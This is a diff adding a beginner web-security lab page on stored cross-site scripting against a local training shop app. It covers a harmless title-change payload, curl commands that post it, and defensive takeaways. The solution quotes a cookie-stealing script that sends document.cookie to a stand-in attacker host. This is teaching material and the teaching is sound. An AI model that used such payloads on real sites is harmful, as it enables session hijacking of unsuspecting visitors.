@@ -1,0 +1,87 @@
+---
+title: "Lab 6: Cross-site scripting"
+kind: lab
+difficulty: beginner
+minutes: 30
+sidebar:
+  order: 106
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Reuse the Acme Lab Shop container. Every product page has a comment form that posts to `/product/<id>/comment`. The template renders each comment's body with Jinja's `|safe` filter:
+
+```jinja
+{% for c in comments %}<p><strong>{{c.author}}:</strong> {{c.body|safe}}</p>{% endfor %}
+```
+
+## Objective
+
+Post a comment containing a script, confirm it runs for anyone who later views the page (a stored XSS, not merely reflected back to you), and explain what a real attacker would do with that instead of the harmless proof-of-concept used here.
+
+## Walkthrough
+
+1. Open `http://127.0.0.1:5001/product/1/` in a browser and look at the existing comments.
+2. Post a new comment whose body is a small, harmless script, such as one that changes the page's title. Something visible and undeniable, nothing that touches cookies or other sites.
+3. Reload the page (ideally in a private/incognito window, to confirm this is not just your own browser remembering a form submission) and confirm the script runs automatically, with no further action from you.
+4. Open the page's source (not the rendered DOM) and find exactly where your script tag ended up.
+5. Remove the `|safe` filter from `product.html` by hand, restart the app, and repeat the same comment submission. What happens to the script this time, and why?
+6. Put `|safe` back, and instead think through, without actually doing it, what a real attacker's payload would do differently: read `document.cookie`, and send it to a server the attacker controls.
+
+## Hints
+
+<Hint n={1}>`<script>document.title = "pwned-by-xss"</script>` is harmless, visible, and leaves no doubt about whether it ran.</Hint>
+<Hint n={2}>Jinja2 escapes variables by default. `|safe` is an explicit, deliberate opt-out of that protection.</Hint>
+<Hint n={3}>"Stored" means the payload is sitting in the database already: the next visitor does not need to click anything special at all.</Hint>
+
+## Solution
+
+<Solution>
+
+```bash
+curl -s -X POST -d 'author=mallory&body=<script>document.title="pwned-by-xss"</script>' \
+  http://127.0.0.1:5001/product/1/comment
+curl -s http://127.0.0.1:5001/product/1/
+```
+
+The second request's HTML includes, verbatim, inside the page:
+
+```html
+<p><strong>mallory:</strong> <script>document.title="pwned-by-xss"</script></p>
+```
+
+Opening the product page in any browser now changes its title to `pwned-by-xss` the moment the page loads, for **every** visitor, not just the one who posted the comment. That is what makes this a **stored** XSS: the payload lives in the `comments` table and fires automatically for anyone who views that product, indefinitely, until someone removes it.
+
+Removing `|safe` and resubmitting the same comment produces a page where the literal text `<script>document.title="pwned-by-xss"</script>` appears on screen, as visible text, because Jinja2's default auto-escaping turned `<` into `&lt;` and so on before the browser ever saw it. The browser renders what it was actually given: harmless text, not a tag.
+
+A real payload in place of the harmless title-change would instead do something like:
+
+```html
+<script>fetch('https://attacker.example/steal?c=' + document.cookie)</script>
+```
+
+Anyone who views the comment while logged in sends their own session cookie to the attacker, who can then use it to impersonate them without ever knowing their password. This lab stops short of demonstrating that step, since it requires a second party and a server to receive the stolen data, but the mechanism is identical to the title-change proof-of-concept: whatever script executes, executes with the victim's browser, session, and permissions.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Never disable a template engine's automatic output escaping for user-supplied content. If rich text (bold, links) is genuinely needed, sanitise it through an allowlist-based HTML sanitiser, not by trusting raw input.
+- Add a Content-Security-Policy header that disallows inline scripts (`script-src 'self'`), which would have stopped this exact payload from executing even if the escaping failed.
+- Mark session cookies `HttpOnly` so client-side JavaScript, including an attacker's injected script, cannot read them even if XSS does occur.
+- Treat every place user input is rendered back into a page, not just obvious ones like comments, as a potential XSS surface: usernames, filenames, error messages, and HTTP headers reflected into HTML have all been real-world XSS sources.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
